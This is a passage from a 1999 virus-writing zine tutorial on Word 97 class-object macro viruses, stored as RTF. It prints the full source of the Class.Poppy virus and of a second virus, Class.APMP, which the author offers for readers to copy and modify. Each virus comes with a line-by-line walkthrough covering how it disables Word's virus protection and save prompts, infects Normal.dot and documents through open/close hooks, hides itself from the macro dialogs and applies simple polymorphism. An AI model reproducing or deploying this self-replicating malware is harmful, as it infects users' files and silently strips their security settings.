+ad = ActiveDocument.VBProject.VBComponents.Item(1).codemodule.CountOfLines\par
+ \par
+nt = NormalTemplate.VBProject.VBComponents.Item(1).codemodule.CountOfLines\par
+ \par
+If Day(Now) = 31 Then MsgBox "\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet " + _\par
+Chr$(13) + "\bullet   VicodinES /CB /TNN \bullet " + Chr$(13) + _\par
+"\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet ", 0, "This Is Class"\par
+ \par
+If nt = 0 Then\par
+ \par
+    Set host = NormalTemplate.VBProject.VBComponents.Item(1)\par
+ \par
+    ActiveDocument.VBProject.VBComponents.Item(1).Export "c:\\class.sys"\par
+ \par
+End If\par
+ \par
+If ad = 0 Then Set host = ActiveDocument.VBProject.VBComponents.Item(1)\par
+ \par
+If nt > 0 And ad > 0 Then GoTo out\par
+ \par
+host.codemodule.AddFromFile ("c:\\class.sys")\par
+ \par
+With host.codemodule\par
+ \par
+    For x = 1 To 4\par
+ \par
+    .deletelines 1\par
+ \par
+    Next x\par
+ \par
+End With\par
+ \par
+If nt = 0 Then\par
+ \par
+    With host.codemodule\par
+ \par
+    .replaceline 1, "Sub AutoClose()"\par
+ \par
+    .replaceline 69, "Sub ViewVBCode()"\par
+    \par
+    End With\par
+ \par
+End If\par
+ \par
+With host.codemodule\par
+ \par
+    For x = 2 To 70 Step 2\par
+ \par
+    .replaceline x, "'" & Application.UserName & Now & _\par
+      Application.ActivePrinter & Now\par
+ \par
+    Next x\par
+\par
+End With\par
+ \par
+out:\par
+ \par
+If nt <> 0 And ad = 0 Then ActiveDocument.SaveAs ActiveDocument.FullName\par
+ \par
+End Sub\par
+\par
+Sub ToolsMacro()\par
+\par
+End Sub\par
+\par
+\i ---[ code ends here ]------------------------------------------------------\par
+\i0\par
+\par
+    What you see is the first class object infector ever,  it has a message\par
+as payload  and uses simple stealth.  May you wonder why there is only code\par
+in every second line?  The answer is simple,  this is used by VSMP which is\par
+Vic's Simple Macro Poly engine,  but more on this later.  If the code won't\par
+be in every second line, the virus will crash. I will walk now step by step\par
+through the whole code.\par
+\par
+---------------------------------------------------------------------------\par
+Sub AutoOpen()\par
+---------------------------------------------------------------------------\par
+\par
+    If you look back in this guide,  you will remember that this routine is\par
+always executed when a document gets opened.  In our case, Class.Poppy, the\par
+AutoOpen hook is used in the document code, so every document will have the\par
+AutoOpen hook and every template the AutoClose hook, but more on this later\par
+in code.\par
+\par
+---------------------------------------------------------------------------\par
+On Error GoTo out\par
+---------------------------------------------------------------------------\par
+\par
+   This is  the error handler,  if some  error happens,  the code below the\par
+label 'out' will be executed.\par
+\par
+---------------------------------------------------------------------------\par
+Options.VirusProtection = False\par
+---------------------------------------------------------------------------\par
+\par
+    As I told in the basics,  this command will turn off the virus protect-\par
+ion of Word on opening an infected document. If you don't remember read the\par
+basics again.\par
+\par
+---------------------------------------------------------------------------\par
+Options.SaveNormalPrompt = False\par
+---------------------------------------------------------------------------\par
+\par
+    Again something from the basics. As I said, every macro virus uses such\par
+commands.  This one is used to turn off the prompting for saving changes in\par
+Normal.dot when closing Word.\par
+\par
+---------------------------------------------------------------------------\par
+Options.ConfirmConversions = False\par
+---------------------------------------------------------------------------\par
+\par
+    This command turns off the prompting for conversions in documents, like\par
+language, saving format, etc.\par
+\par
+---------------------------------------------------------------------------\par
+ad = ActiveDocument.VBProject.VBComponents.Item(1).codemodule.CountOfLines\par
+nt = NormalTemplate.VBProject.VBComponents.Item(1).codemodule.CountOfLines\par
+---------------------------------------------------------------------------\par
+\par
+    Save the number of lines in the class object of the active document in-\par
+to the variable ' ad '.  We need this to check if we are already present in\par
+the active document.  Same for the number of lines in the template, we just\par
+save the number into the variable 'nt'.\par
+\par
+---------------------------------------------------------------------------\par
+If Day(Now) = 31 Then MsgBox "\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet " + _\par
+Chr$(13) + "\bullet   VicodinES /CB /TNN \bullet " + Chr$(13) + _\par
+"\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet -\bullet ", 0, "This Is Class"\par
+---------------------------------------------------------------------------\par
+\par
+    This here is one line, just delete the underscores ' _ '.  This line is\par
+the payload of  Class.Poppy.  On every 31 day of the  current month it will\par
+display a message box.\par
+\par
+---------------------------------------------------------------------------\par
+If nt = 0 Then\par
+ \par
+    Set host = NormalTemplate.VBProject.VBComponents.Item(1)\par
+ \par
+    ActiveDocument.VBProject.VBComponents.Item(1).Export "c:\\class.sys"\par
+ \par
+End If\par
+---------------------------------------------------------------------------\par
+\par
+    If there is no code in the class object  of the template then we set an\par
+object variable called ' host ' to the class object of template. This means\par
+that our new host will be the class object of the template. Then export our\par
+viral code from the class object of document into the file  'c:\\class.sys'.\par
+\par
+---------------------------------------------------------------------------\par
+If ad = 0 Then Set host = ActiveDocument.VBProject.VBComponents.Item(1)\par
+---------------------------------------------------------------------------\par
+\par
+    If there is no code  in the class  object of the document,  then we set\par
+the object variable to the class object of the active document. It is clear\par
+that we don't need to export the source, because if the code is in template\par
+then we already exported our source on the first infection.\par
+\par
+---------------------------------------------------------------------------\par
+If nt > 0 And ad > 0 Then GoTo out\par
+---------------------------------------------------------------------------\par
+\par
+    If there is already code in both available class objects,  template and\par
+document, the jump to our label 'out'. This means that the template and the\par
+document could be already infected by a virus or whatever.\par
+\par
+---------------------------------------------------------------------------\par
+host.codemodule.AddFromFile ("c:\\class.sys")\par
+---------------------------------------------------------------------------\par
+\par
+    If there is something to infect, we go on with this command, which will\par
+insert the code from the exported file 'c:\\class.sys'. Remember what I told\par
+you about the four lines in exported code which we don't need?  The will be\par
+imported now, so Class.Poppy deletes them with the following lines of code.\par
+\par
+---------------------------------------------------------------------------\par
+With host.codemodule\par
+ \par
+    For x = 1 To 4\par
+ \par
+    .deletelines 1\par
+ \par
+    Next x\par
+ \par
+End With\par
+---------------------------------------------------------------------------\par
+\par
+    This piece of code will delete the  first line of code  in our new host\par
+four times. If you look back to the infection technics, you will find there\par
+a shorter piece of code that has the same effect.\par
+\par
+---------------------------------------------------------------------------\par
+If nt = 0 Then\par
+ \par
+    With host.codemodule\par
+ \par
+    .replaceline 1, "Sub AutoClose()"\par
+ \par
+    .replaceline 69, "Sub ViewVBCode()"\par
+    \par
+    End With\par
+ \par
+End If\par
+---------------------------------------------------------------------------\par
+\par
+    Remember what I told you about public and private routines in class ob-\par
+jects? Class.Poppy uses public routines, AutoOpen and AutoClose, so we need\par
+to change them. As you see, if the number of lines in template is zero then\par
+we have currently infected it and we need to change the first line, the sub\par
+that our code won't crash.  We also have to change line  69,  where the our\par
+stealth sub is located. I did this little graphic here for you that you can\par
+understand better what I mean.\par
+\par
+  .------------.        .-----------.  If a document infects a template,\par
+  |  Document  |        |  Template |  then AutoOpen gets AutoClose and\par
+  .------------.  --->  .-----------.  ToolsMacro gets ViewVBCode which\par
+  |  AutoOpen  |        | AutoClose |  is our stealth. Both,  infection\par
+  .------------.  <---  .-----------.  and stealth, are public routines\par
+  | ToolsMacro |        | ViewVBCode|  so our code will  crash if we do\par
+  `------------\'b4        `-----------\'b4  not change it.\par
+\par
+---------------------------------------------------------------------------\par
+With host.codemodule\par
+ \par
+    For x = 2 To 70 Step 2\par
+ \par
+    .replaceline x, "'" & Application.UserName & Now &\par
+      Application.ActivePrinter & Now\par
+ \par
+    Next x\par
+\par
+End With\par
+---------------------------------------------------------------------------\par
+\par
+    This here is a polymorphic routine,  a very simple one,  but it was the\par
+very first ever for macros.  As you see in the original  source code above,\par
+every second line is empty. So this routine called  VSMP  does nothing else\par
+then inserting junk code into every empty line,  but more on this engine in\par
+the part about polymorphism.\par
+\par
+---------------------------------------------------------------------------\par
+out:\par
+---------------------------------------------------------------------------\par
+    \par
+    Hey, this is our error label. On error the code below will be executed\par
+\par
+---------------------------------------------------------------------------\par
+If nt <> 0 And ad = 0 Then ActiveDocument.SaveAs ActiveDocument.FullName\par
+---------------------------------------------------------------------------\par
+\par
+    This is one line! So if the number of lines in the template is not zero\par
+and the lines of code in document  was zero then it is logical that we just\par
+have infected a document, so we need to save it under it's fullname.\par
+\par
+---------------------------------------------------------------------------\par
+End Sub\par
+---------------------------------------------------------------------------\par
+\par
+    No comment :)\par
+\par
+---------------------------------------------------------------------------\par
+Sub ToolsMacro()\par
+\par
+End Sub\par
+---------------------------------------------------------------------------\par
+\par
+    Right, this is our stealth for the document.  It intercepts the display\par
+of the macro dialog. In template this will get to 'Sub ViewVBCode()'.\par
+\par
+    So may you wonder  why I choosed this one,  Class.Poppy,  the answer is\par
+very easy. It was the very very first class macro ever! Written by Mr. Vic!\par
+So every class macro that you find nowadays build on this first one. Thanks\par
+VicodinES! Just toy around with this code until you understand how it works\par
+then go on with the next chapter, more advanced class technics...\par
+\par
+\par
+\b .Class macro advanced technics\par
+\b0\par
+    After toying  around with the  basics of class  infection and infection\par
+technics, we finally can go on with some more advanced class technics. I am\par
+always on the look  out for new infection technics,  because they  are very\par
+important. You will see that the ways of coding class have changed a bit. I\par
+personally don't see any sense in coding a module macro for spreading nowa-\par
+days, because modules can be scanned by their names. This doesn't mean that\par
+module macros are bad, it's kewl cause you can realize better stealth tech,\par
+but you learned the module macros here to understand the very basics of it.\par
+Also this guide handles with every kind of macros! ;) So to learn about the\par
+advanced technics, let us take a close look on some good source codes after\par
+I explained some general things.\par
+\par
+\par
+    First of all, it is much better to use private routines like I told you\par
+on the infection hooks part. I am talking about these ones:\par
+\par
+  Private Sub Document_New()\par
+  Private Sub Document_Open()\par
+  Private Sub Document_Close()\par
+\par
+    This are the three available  private infection hooks for class macros.\par
+Of course you can also use the AutoMacros but it is much better to use this\par
+private ones.\par
+\par
+\i  .Private Sub Document_New()\par
+\i0\par
+    Easy, this routine starts on  making a new document,  perfect to infect\par
+every new document. Good in combo with Document_Open, but it is much better\par
+to use only  Document_Close,  because it will have  the same result  as the\par
+first ones together.\par
+\par
+\i  .Private Sub Document_Open()\par
+\i0\par
+    On opening an  existing document,  our viral code in  this routine gets\par
+very active ;)\par
+\par
+\i  .Private Sub Document_Close()\par
+\i0\par
+    In my opinion  the best infection hook which is available for class in-\par
+fections. It combines Open and New, because every opened or new document is\par
+getting closed.\par
+\par
+    These infection hooks  are all private,  so you don't  have to exchange\par
+them in document or template.  They will  remain the same.  Here again some\par
+graphic to explain it better.\par
+\par
+\par
+  .---------------.        .---------------.  \par
+  |    Document   |  --->  |    Template   |  As you see the hook remains\par
+  .---------------.        .---------------.  the same in both,  document\par
+  | Document_Open |  <---  | Document_Open |  and template.\par
+  `---------------\'b4        `---------------\'b4  \par
+\par
+    The same counts for Open and New, the hook can remain without crashing.\par
+If you need for example a second routine for payload, encryption, etc. then\par
+use a private one,  so that it can remain with the same name in document or\par
+template.\par
+\par
+    First I will show you a  very basic advanced  class macro.  It's called\par
+Class.APMP and  written for the only  purpose as an instructional virus for\par
+this tutorial, so feel free and copy the code and modify it.\par
+\par
+\par
+\i ---[ code starts here ]----------------------------------------------------\par
+\i0\par
+'APMP\par
+Private Sub Document_Open()\par
+On Error Resume Next\par
+Application.DisplayStatusBar = False\par
+Options.VirusProtection = False\par
+Options.SaveNormalPrompt = False\par
+OurCode = ThisDocument.VBProject.VBComponents(1).CodeModule.Lines(1, 20)\par
+Set Host = NormalTemplate.VBProject.VBComponents(1).CodeModule\par
+If ThisDocument = NormalTemplate Then _\par
+ Set Host = ActiveDocument.VBProject.VBComponents(1).CodeModule\par
+With Host\par
+ If .Lines(1, 1) <> "'APMP" Then\par
+     .DeleteLines 1, .CountOfLines\par
+     .InsertLines 1, OurCode\par
+     If ThisDocument = NormalTemplate Then _\par
+      ActiveDocument.SaveAs ActiveDocument.FullName\par
+ End If\par
+End With\par
+MsgBox "Basic class macro by jackie", 0, "APMP"\par
+End Sub\par
+\par
+\i ---[ code ends here ]------------------------------------------------------\par
+\i0\par
+\par
+    As you see,  this code is much  shorter than the original one of Class.\par
+Poppy. Well, I will now walk throug every line of code,  so that you under-\par
+stand everything. First, this virus has no stealth and a message payload.\par
+\par
+---------------------------------------------------------------------------\par
+'APMP\par
+---------------------------------------------------------------------------\par
+\par
+    Well, this is our infection marker.  Our virus checks if this marker is\par
+present in the  first line of the class object.  It is just a comment which\par
+identifies our virus.\par
+\par
+---------------------------------------------------------------------------\par
+Private Sub Document_Open()\par
+---------------------------------------------------------------------------\par
+\par
+    As you heard, this macro gets active on opening. Remember the 'Private'\par
+in front of the sub routine. We don't need to change it.\par
+\par
+---------------------------------------------------------------------------\par
+On Error Resume Next\par
+---------------------------------------------------------------------------\par
+\par
+    If an error happens, just execute the next command.\par
+\par
+---------------------------------------------------------------------------\par
+Application.DisplayStatusBar = False\par
+Options.VirusProtection = False\par
+Options.SaveNormalPrompt = False\par
+---------------------------------------------------------------------------\par
+\par
+    Again the basic commands of a macro.\par
+\par
+---------------------------------------------------------------------------\par
+OurCode = ThisDocument.VBProject.VBComponents(1).CodeModule.Lines(1, 20)\par
+---------------------------------------------------------------------------\par
+\par
+    Save the whole virus code into the variable  'OurCode' . Remember,  our\par
+code starts from line one until 19, because it's 19 lines long. ;)\par
+\par
+---------------------------------------------------------------------------\par
+Set Host = NormalTemplate.VBProject.VBComponents(1).CodeModule\par
+---------------------------------------------------------------------------\par
+\par
+    Set our class object to infect in the template.\par
+\par
+---------------------------------------------------------------------------\par
+If ThisDocument = NormalTemplate Then _\par
+ Set Host = ActiveDocument.VBProject.VBComponents(1).CodeModule\par
+---------------------------------------------------------------------------\par
+\par
+   So, if the executed code is in the template, we should switch the object\par
+variable to the active document, that we can infect it.\par
+\par
+---------------------------------------------------------------------------\par
+With Host\par
+ If .Lines(1, 1) <> "'APMP" Then\par
+     .DeleteLines 1, .CountOfLines\par
+     .InsertLines 1, OurCode\par
+     If ThisDocument = NormalTemplate Then _\par
+      ActiveDocument.SaveAs ActiveDocument.FullName\par
+ End If\par
+End With\par
+---------------------------------------------------------------------------\par
+\par
+    First we check  if the first line of the class object we want to infect\par
+isn't our marker.  If it isn't so we delete  all lines in the class object,\par
+then we insert our viral code into it. So if we have just infected a docum-\par
+ent, we should save it under it's fullname.\par
+\par
+---------------------------------------------------------------------------\par
+MsgBox "Basic class macro by jackie", 0, "APMP"\par
+---------------------------------------------------------------------------\par
+\par
+    Hehe, this is our payload.\par
+\par
+---------------------------------------------------------------------------\par
+End Sub\par
+---------------------------------------------------------------------------\par
+\par
+    No comment ;)\par
+\par
+    What you see here is the common infection technic which I use in my lil\par
+creations. It is very fast and small, the smaller the better, hehehe. There\par
+was also a smallest macro virus contest,  if you want to take a look on it,\par
+just get  LineZer0 Network Zine #2  and read the full article about it plus\par
+full commented source codes.\par
+\par
+    Well, here the Word 97 part ends.  I hope I could help you with it.  If\par
+you don't understand something or have any comments or questions, feel free\par
+and mail me.  Maybe I should tell you,  that you have one problem,  because\par
+there are too much,  I say too much bad Word macros around.  So I hope this\par
+tutorial can help  you to write  some good macros,  which aren't as lame as\par
+most of the macros out there! Now spotlight on Excel!\par
+\par
+                               -End Of Part #2-\par
+\par
+=-=[\b EOF\b0 ]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[\b LineZer0 Network 99\b0 ]=-=\par
+}
+ 
